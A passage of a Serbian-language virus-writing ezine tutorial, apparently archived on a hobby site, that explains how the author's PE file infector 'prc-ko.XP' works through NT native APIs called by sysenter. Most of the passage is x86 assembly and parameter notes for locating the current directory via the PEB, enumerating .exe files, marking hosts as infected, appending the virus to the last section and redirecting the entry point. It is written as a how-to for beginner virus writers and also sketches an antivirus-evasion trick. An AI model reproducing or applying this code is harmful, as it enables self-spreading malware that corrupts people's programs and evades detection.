+                   ispravan) NT koristi Optional na vise mesta, sto podrazumeva da  
+                   ako je jedan OPTIONAL null drugi mora biti prosledjen 
+MaximumSize - ovo je qword, ako mapiramo fajl moze biti null ako zelimo da mapiramo  
+              samo velicinu fajla, medjutim kad pisemo virus mi ocemo da uvecamo 
+              fajl, dakle ovaj qword mora biti setovan na file-size + 1000h (ja  
+              koristim 1000h za virus) Ne znam sta ce mi toliko, ali neka bude 
+              PAGE_ALIGNED :) 
+
+PageAttributes   - PAGE_READWRITE 
+SectionAttrributes - SEC_FILE  
+                            SEC_IMAGE  
+                            SEC_RESERVE  
+                            SEC_COMMIT  
+                            SEC_NOCACHE 
+Moze da bude kombinacija ovih flagova, kako me mrzi da im nalazim pravo  
+znacenje i da kopam po DDK, ja traceom dobih 80000000h i radi odlicno 
+FileHandle          -  FileHandle koji smo dobili sa NtOpenFile (NE POINTER NA  
+FILE HANDLE) 
+
+ 
+E ovo je smrt procedura, tako laka preko kernel32.dll tako jebena preko ring0 :)        
+NtMapViewOfSection( 
+
+       IN HANDLE               SectionHandle, 
+       IN HANDLE               ProcessHandle, 
+       IN OUT PVOID            *BaseAddress OPTIONAL, 
+       IN ULONG                ZeroBits OPTIONAL, 
+       IN ULONG                CommitSize, 
+       IN OUT PLARGE_INTEGER   SectionOffset OPTIONAL, 
+       IN OUT PULONG           ViewSize, 
+       IN SECTION_INHERIT      InheritDisposition, 
+       IN ULONG                AllocationType OPTIONAL, 
+       IN ULONG                Protect );                 
+   
+SectionHandle - handle koji smo dobili sa NtCreateSection 
+ProcessHandle - Evo onog process handle!?!? -1 za nas proces :) 
+BaseAddress   - Pa iako kazu Optional moramo dati parametar, dakle pointer na  
+                promenljivu koja prima adresu mapiranog sectiona. promenljivu  
+                postaviti na 0 ako ocete da se memorija bilo gde alocira ili na 
+                odredjenu vrednost ako vam je stalo da se memorija locira na  
+                odredjenom mestu 
+
+ZeroBits      -     ??? nula, ko ga jebe kad je optional 
+CommitSize    -     postavljeno na null od strane kernel32, pa ga i ja postavljam 
+                    na 0 
+SectionSizeOffset - qword, postaviti qword na 0 jer zelimo da mapiranje pocne od 
+                    pocetka sectiona koji smo napravili sa NtCreateSection 
+ViewSize          - Velicina fajal + extra dodtaka za virus (ono sto je kod NtCreateSection 
+                    MaximumSize iliti qword, ovde je dword ali ista velicina) Uz 
+                    to ovo je pointer na promenljivu jer je IN OUT 
+InheritDispositin - 1 postavljeno od strane kernel32.dll i od prc-ko.XP takodje 
+AloocationType    - null, mada moze da bude MEM_COMMIT/ MEM_RESERVE, nisam probao  
+                    i ne znam kako ce se ponasati sa tim flagovima, premda  
+                    kernel32.dll postavlja null 
+Protect           - PAGE_NOACCESS  
+                          PAGE_READONLY  
+                          PAGE_READWRITE  
+                          PAGE_WRITECOPY  
+                          PAGE_EXECUTE  
+                          PAGE_EXECUTE_READ  
+                          PAGE_EXECUTE_READWRITE  
+                          PAGE_EXECUTE_WRITECOPY  
+                          PAGE_GUARD  
+                          PAGE_NOCACHE  
+                          PAGE_WRITECOMBINE 
+Moze biti neki od ovih flagova, ali ja koristim 4 posto sam to dobio tracovanjem 
+MapViewOfFile kroz kernel32 sa PAGE_READWRITE 
+I poslednji korisni NT native API, nisam nasao nejgovu dokumentaciju u DDK, ali  
+sam je naso u NT Uncoumented jeeeeeeeeeeeeeee :  
+NtQueryDirectoryFile( 
+
+       IN HANDLE               FileHandle, 
+       IN HANDLE               Event OPTIONAL, 
+       IN PIO_APC_ROUTINE      ApcRoutine OPTIONAL, 
+       IN PVOID                ApcContext OPTIONAL, 
+       OUT PIO_STATUS_BLOCK    IoStatusBlock, 
+       OUT PVOID               FileInformation, 
+       IN ULONG                Length, 
+       IN FILE_INFORMATION_CLASS FileInformationClass, 
+       IN BOOLEAN              ReturnSingleEntry, 
+       IN PUNICODE_STRING      FileMask OPTIONAL, 
+       IN BOOLEAN              RestartScan );        
+                           
+FileHandle - handle od direktorijuma (dobija se sa NtOpenFile, tako radi FindFirstFile) 
+Event      - ??? null 
+ApcRoutine - ??? null 
+ApcContext - ??? null 
+IoStatusBlcok - pointer na IO_STATUS_BLOCK strukturu 
+FileInformation - buffer koji prima odrednje podatke ja ga turim na 256:dword 
+Length          - velicina buffera u bajtovima 
+FileInformationClass - je ustvari enum tip, i moze biti od 1-?? mozda 30 sve u  
+svemu nama za za pretragu treba 3 (FileBothDirectoryInformation) i gore pomenuta 
+struktura 
+ReturnSingleEntry - 1 ili 0 
+                    1 vrati samo podatke za 1 fajl 
+                    0 vrati podatke za sve fajlove, tu nam je od znacaj  
+                    NextEntryOffset 
+FileMask - UNICODE_STRING... *.exe ? E nije vec "<.exe" unicode :) Zasto,  
+         bog ce sam znati sto su tako uradili, ali to se dobija tracovanjem... 
+         Takodje ovo treba koristiti samo prilikom prvog searcha... dok je  
+         za sledeci null 
+RestartScan - koliko vidim i FindFirstFileA/W i FindNextFileA/W 
+              ovo setuju na 0 pa ne vidim razlog sto bi mi bili izuzetak 
+
+E tako to su najvaznije strukture i APIz koje prc-ko.XP korsti... Sad predjimo na  
+infekciju i sam taok prc-ko.XP: 
+
+ 
+C PRC-KO.XP U PRAKSI 
+
+1. Da vidimo da vidimo, okle prc-ko.XP-u direktorjum 
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~ 
+
+Naime da bi mogli nekako otvoriti trenutni direktorjum moramo da znamo 2 stvari: 
+1. Direktorjum mora bitu u NT Path obliku 
+2. Kako da znamo ime direktorijuma 
+        
+1. Odogovor na prvo pitanje je prost. 
+NT PATH za lokalni drajv (valjda se tako zove) mora da pocinje sa \??\ unicode, 
+vise necu naznacavati da je rec o UNICODE, jer sve na NT ispod haube je UNICODE... 
+tako da to morate imati u vidu... Jasno? da ... idemo dalje 
+        
+2. Odgovor na ovo pitanje je isto prost ko pasulj ako znamo malo vise o TEB/PEB  
+internim strukturama. 
+Naime na FS:[0] nalazi se TEB, Thread Enviroment Block koji nam pokazuje na PEB  
+(Process Enviroment Block), koji sadrzi mnogo lepih stvari za nas, adrese dll-ova,  
+ali za nas je najbitniji deo strukture PEB koji se zove __RTL_USER_PROCESS_PARAMETERS 
+typedef struct _RTL_USER_PROCESS_PARAMETERS { 
+       ... 
+       HANDLE                  StdErrorHandle; 
+       UNICODE_STRING          CurrentDirectoryPath; 
+       HANDLE                  CurrentDirectoryHandle; 
+       ... 
+       RTL_DRIVE_LETTER_CURDIR DLCurrentDirectory[0x20]; 
+       } RTL_USER_PROCESS_PARAMETERS 
+                      
+Dakle eto ga UNICODE_STRING struktura koja pokazuje na CurentDirectory, posto je 
+CurrentDirectrory UNICODE ali DosPath, taj dir moramo preraditi da bude  
+\??\curent_drecitory Evo i deo koda iz prc-ko.XP koji radi to : 
+<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<< 
+                     mov    eax, dword ptr FS:[30h] 
+                     mov    eax, dword ptr [eax+10h] 
+                     add    eax, 24h                    ;CURDIR from PEB/_RTL_USER_PROCESS_PARAMETERS 
+                                          
+                     push   eax                         ;da sacuvamo EAX jer cemo prvo da unicodujemo \??\ 
+                     lea    edi, unicode 
+                     @pushsz       <"\??\"> 
+                     pop    esi 
+                     @ansi2unicode 
+                     pop    esi 
+                     add    esi, 4                      ;u esi adresa direktorjuma 
+                     mov    esi, [esi] 
+                     sub    edi, 2                      ;da skinemo \u0000 koje je @ansi2unicode napravio 
+__copy_unicode:                      
+                     lodsw 
+                     stosw 
+                     test   ax, ax 
+                     jz    __exit_copy_unicode 
+                     jmp    __copy_unicode 
+__exit_copy_unicode:  
+<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<< 
+
+i voila, u unicode lokalnoj promenljivoj imamo \??\C:\tasm32\prc-ko\ 
+
+Prosto zar ne? khm, zavisi odakle posmatrate, meni je prosto, mozda vam nije, ali  
+se da brzo ukapirati ako petaljet malo sa PEB. Skinite livekd i u napad na PEB/TEB  
+i da vidimo sta cete interesantno naci :) 
+
+ 
+2. Ajde da trazimo malo fajlove 
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~ 
+I ovde dolazi do izrazaja najtezi deo posla, najdosadniji, a to je trazenje fajlova. 
+kernel32.dll ne koristi proste mehanizme ovde, kao i kod ostalih funkcija, pa je 
+ovo bilo malo mucno napraviti da radi, ali boga mu njegovog radi :) 
+Za ovo nam treba NtQueryDirectoryFile sa FileBothDirectoryInformation klasom i  
+normalno file mask "<.exe" + handle od trenutnog direktorijuma dobijen ili iz 
+_RTL_USER_PROECESS_PARAMETERS ili dobijen sa NtOpenFile (dir handle me je zafrkavao  
+iz _RTL_USER... pa sam koristio NtOpenFile) 
+I idemo opet deo koda : 
+        
+                     push   4021h 
+                     push   3 
+                     lea    eax, ioblock 
+                     push   eax 
+                     lea    eax, object 
+                     push   eax 
+                     push   100001h 
+                     lea    eax, dir_handle 
+                     push   eax 
+                     @sysenter     NtOpenFile, 6 
+Voila, sad imamo handle od trenutnog direktorijuma (dobijeno tracovanjem kernel32.dll) 
+E sad moramo da napravimo file_mask, kod je mnogo laksi za razumevanje pa idem  
+direktno na njega. 
+
+                     lea    edi, fmask 
+                     @pushsz       <"<.exe"> 
+                     pop    esi 
+                     @ansi2unicode 
+                     lea    esi, au_str 
+                     lea    edi, fmask 
+                     call   RtlInitUnicodeString, esi, edi 
+                      
+Dakle prosto, "<.exe" pretvaramo u unicode i pravimo UNICODE_STRING preko 
+RtlInitUnicodeString koji sam prepisao iz ntdll.dll (10-12 linija cistog asm) 
+      
+Idemo dalje, pocnimo da trazimo fajlove sad i pozovimo NtQueryDirectoryFile: 
+
+                     push   0 
+                     lea    esi, au_str 
+                     push   esi 
+                     push   1 
+                     push   3 
+                     push   256*2 
+                     lea    esi, path 
+                     push   esi 
+                     lea    esi, ioblock 
+                     push   esi 
+                     push   null 
+                     push   null 
+                     push   null 
+                     push   dir_handle 
+                     @sysenter     NtQueryDirectoryFile, 11 
+Posto sam ovako lep izgled NtQueryFile dobio tracovanjem + gledanje u opis same  
+API, mislim, da je nije potrebno objasnjavati, lepsi je deo koda koji nam daje  
+fajl posle ovog poziva. 
+      
+                     lea    esi, path 
+                     mov    eax, [esi.FileNameLength] 
+                     lea    edi, [esi.FileName] 
+                     mov    word ptr[edi+eax], null 
+                     call   OpenAndInfect,  edi, dir_handle 
+Ukratko, esi ima adresu buffera u koji smo smestili ono sto nam je od strane  
+NtQueryDirectoryFile vraceno 
+             eax, ima duzinu u bajtovima imena fajla 
+             edi, pokazuje na pocetak imena fajla 
+             mov  word ptr[edi+eax], null je jasno, stavlajmo 00 na kraj imena  
+             fajla i onda pozivamo funkciju OpenAndInfect kojoj prdajemo ime_fajla, 
+             i handle od trenutnog direktorijuma 
+     
+Trazenje drugih exe fajlova je identicno s tim sto umesto FileMask predajemo  
+nulli sve ostalo je isto Da ne bude zabune to je pretposlednji argument (onaj  
+deo lea esi, au_Str, push esi) bice zamenjen sa push null, za vise detalja imate 
+kod od prc-ko.XP... 
+     
+3. Ono STO VAM NISU REKLI U SKOLI 
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~ 
+    Ono STO VAM NISU REKLI U SKOLI A BITNO JE : 
+    SVE NT NATIVE API CE U EAX DA VRATE GRESKU, AKO JE EAX == 0 FUNKCIJA JE USPELA!!!!  
+    Dakle posle poziva NT Apija morate da imate kod: 
+    test      eax, eax 
+    jnz       __exit_code (ili sta vec nameravate da uradite posle greske) 
+     
+4. Prosta infekcija koju prc-ko.XP koristi i kako je uraditi 
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~ 
+Za mapiranje fajla u memorju pogledajet source kod prc-ko.XP jer me mrzi da to  
+objasnjavam, pogotovo sto sam vrednosti dobio tracovanjem odredjenih APIja kroz  
+kernel32.dll PRC-KO.XP se ubacuje u poslednji section i redirektuje EP na sebe  
+posle cega skace na hosta. Lepota PRC-KO.XP je da ne moramo da obelezavamo section 
+sa writable jer kod nije samomodifikujuci, a niti cuva podatke u sebi. 
+Dakle infekcija je prosta onda. uostalom infekcije su najlakse kod ovakvih virusa  
+jer samo ubacimo virus i redirectujemo EP na njega. Tako da je to nekih 20-30  
+linija koda. Ako ste pocetnik u inficiranju fajlova, ovo je pravo mesto za vas  
+da naucite osnovu inficiranja PE fajla. Doduse malo naprednija osnova jer necu  
+objasnjavati struktur PE fajla vec idem direktno na infekciju. 
+     
+1. Kad otovorimo neki EXE fajl moramo biti sigurni da je rec o validnom EXE fajlu,  
+to cinimo tako sto prvo proveravamo da li se na pocetku nalzi MZ, a takodje  
+proveravamo da li postoji PE header u fajlu. Kako to izgleda, PRC-KO.XP kaze ovako :                     
+                     mov    ebx, memptr 
+                     mov    ax, 'ZM' 
+                     cmp    word ptr[ebx], ax 
+                     jne    __normal_exit 
+                     add    ebx, [ebx.MZ_lfanew] ;iliti add ebx, dword ptr [ebx+3ch] 
+                     mov    ax, 'EP' 
+                     cmp    word ptr[ebx], ax 
+                     jne    __normal_exit                                     
+2. Red je onda da proverimo da li smo vec inficirali taj fajl, ja mahom koristim 
+   offset 40h od pocetka fajla da oznacim inficirane fajlove pa mu to dodje ovako: 
+                     cmp    dword ptr[edi+40h], signature 
+                     je     __normal_exit               ;yeah, exit 
+                     mov    dword ptr[edi+40h], signature ;mark it as infected 
+3. Ajde da nadjemo poslednji section gde cemo da dodamo virus 
+                     movzx  ecx, [ebx.NT_FileHeader.FH_NumberOfSections] 
+                     mov    eax, ebx 
+                     add    eax, size IMAGE_NT_HEADERS 
+       __last_section: 
+                     add    eax, size IMAGE_SECTION_HEADER 
+                     loop   __last_section 
+Medjutim trik je ovde da sectioni ne moraju da budu organizovani po redosledu po 
+kome ce biti ucitani u memoriju, medjutim, po mom iskustvu sa mojim celim Program  
+Files (zamisli budala infcirala ceo program file prilikom testiranja) to nije  
+slucaj. Tako da sectioni kako su poredjani, tim redom se i dizu u memoriju trako  
+da ovaj kod lepo radi i upucjuje nas na poslednji section. 
+        
+4. Ubacivanje virusa i promena EP je nesto najlakse, ali i najvarljiviji deo koji 
+   mi je oduzeo dosta vremena oko kodiranja blackhand.w32 virusa. Prvo blackhand  
+   je veliki virus (oko 4kb), a drugoolly dbg je tako smoren sa onom zutom 
+   pozadinom da mi muka da ga gledam. No trik je sledeci do kojeg sam dosao: 
+   Ako je SizeOfRawData < od VirtualSize onda se virus kopira na PointerToRawData  
+   + SizeOfRawData medjutim ako je drugaciji slucaj znaci SizeOfRawData > VirtualSize 
+   onda se virus kopira na : PointerToRawData + VirtualSize... Takodje u zavisnosti  
+   od ova dva slucaja zavisi i EP :  u prvom slucaju : 
+
+              if     (SizeOfRawData < VirtualSize) 
+                            ep = VirtualAddress + SizeOfrawData 
+              else 
+                            ep = VirtualAddress + VirtualSize 
+Prosta logika :) zar ne :) 
+Zatim idemo posto uvecavanje VirtualSize, SizeOfRawData i  
+NT_OptionalHeader.OH_SizeOFImage za istu velicinu za koju smo povecali fajl, u  
+ovom slucaju 1000h (skraceno section_size) 
+        
+5. Kopiranje virusa je najlaksi deo, posto znamo gde je novi EP, podesavamo EDI 
+da pokazuje na njega ESI pokazuje na pocetak naseg virusa, a ecx ima duzinu  
+virusa i idemo samo rep movsb iliti kako bi PRC-KO.XP rekao prostim asm jezikom: 
+
+                     mov    edx, [eax.SH_SizeOfRawData] 
+                     cmp    edx, [eax.SH_VirtualSize] 
+                     jb     __SH_SizeOfRawData_Is_Smaller 
+                     mov    edx, [eax.SH_VirtualAddress] 
+                     add    edx, [eax.SH_VirtualSize] 
+                     mov    [ebx.NT_OptionalHeader.OH_AddressOfEntryPoint], edx 
+                     mov    edi, [eax.SH_PointerToRawData] 
+                     add    edi, [eax.SH_VirtualSize] 
+                     add    edi, memptr 
+                     jmp    __copy_virus                      
+       __SH_SizeOfRawData_Is_Smaller: 
+                     mov    edx, [eax.SH_VirtualAddress] 
+                     add    edx, [eax.SH_SizeOfRawData] 
+                     mov    [ebx.NT_OptionalHeader.OH_AddressOfEntryPoint], edx 
+                     mov    edi, [eax.SH_PointerToRawData] 
+                     add    edi, [eax.SH_SizeOfRawData] 
+                     add    edi, memptr 
+       __copy_virus:         
+                     add    [eax.SH_VirtualSize], section_size 
+                     add    [eax.SH_SizeOfRawData], section_size 
+                     add    [ebx.NT_OptionalHeader.OH_SizeOfImage], section_size              
+                     call   __give_me_virus_start 
+       __give_me_virus_start:                                           
+                     pop    esi 
+                     sub    esi, __give_me_virus_start-prc_ko_start 
+                     mov    ecx, virus_size 
+                     rep    movsb 
+
+Voila virus je kopiran EP redirektovan, samo da zatovorimo mapiranu memoriju i  
+idemo na sledeci fajl :)))))))))))) 
+
+I to je ta prosta infekcija, malo naprednije infekcije? EPO, pomeranje .rsrc  
+sectiona u fajlu i ona koja se meni najvise sivjda, a to je da virusom prebrisemo  
+.CODE section, a original zveknemo na kraj fajla. Kad zavrsimo sa infekcijom prosto 
+original prekopiramo umesto virusa i tananana AV nece ni znati da je u pitanju  
+virus :)))) Koja ANTI-HEURISTIK FORA :))))))))))) Kasperski duvaj ga :))))))))) 
+
+ 
+
+D. Reference & toolz 
+       NT Undocumented - http://undocumented.ntinternals.net/ 
+       strace          - http://www.bindview.com/Support/RAZOR/Utilities/Windows/strace_readme.cfm 
+       livekd          - http://www.sysinternals.com/ntw2k/freeware/livekd.shtml 
+       DDK             - google/ ddk_xp.iso 
+       tasm32          - http://asm.digitalblood.org/ 
+       olly dbg        - http://home.t-online.de/home/Ollydbg/ 
+       vmware          - http://www.vmware.com 
+
+F. Zahalnice/Pohvalnice 
+
+       Sundance      -      jedan od najboljih asm kodera na nasim prostorima 
+       Mil0s         -      za C# i hosting 
+       bl00d         -      sto se nikad ne trezni :) i bl00d kako na klizanje :)))))))) 
+       Cookie        -      sto je l00d kao struja sa svojim wormom 
+       BaCkSpAcE     -      do jaja tutorial o snifingu, keve mi moje nikad nisam znao kako to radi :) 
+       Shatterhand   -      samo napred ortak :) amd64 te ceka :)))))) a tek ia64 :))))))))))) 
+       AV shitware   -      Zato sto nam stalno postavljaju nove izazove :)))) 
+       i celom #ugs kanalu, koji je najotkacenija druzina koju sam ikada sreo :)))))))  
+                                                                                                               
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+2x04 Keyboard Hacking Pada Windows
+omega
+@eZine • 1 year ago
+GP32 standard API
+GP32
+@sang • 5 years ago
+GPT-4 Turbo, Assistants API, new modalities and GPTs in ChatGPT
+OpenAI Newsletter
+@eZine • 3 years ago
+Congresso Regionale PRC – Sardegna
+Truncare sas cadenas
+@fcasula45 • 4 months ago
+4th & Inches
+PC Games Docs
+@paradox • 3 years ago
+boz2: show that toilet who's boss 4th of july style
+The Blizzard of oz
+@eZine • 4 years ago
+Console64 Issue 3 - May 4th, 1997
+Console64
+@Nintendo64 • 7 years ago
+PlayStation Worldwide Game Release List v6.0 [ July 4th , 1996 ]
+Playstation
+@PS_2 • 7 years ago
+Imitation of Life: Advanced system for native Artificial Evolution
+valhalla
+@eZine • 10 months ago
+Conquest of the West and the Native Americans problem
+Indios
+@redusa • 10 months ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
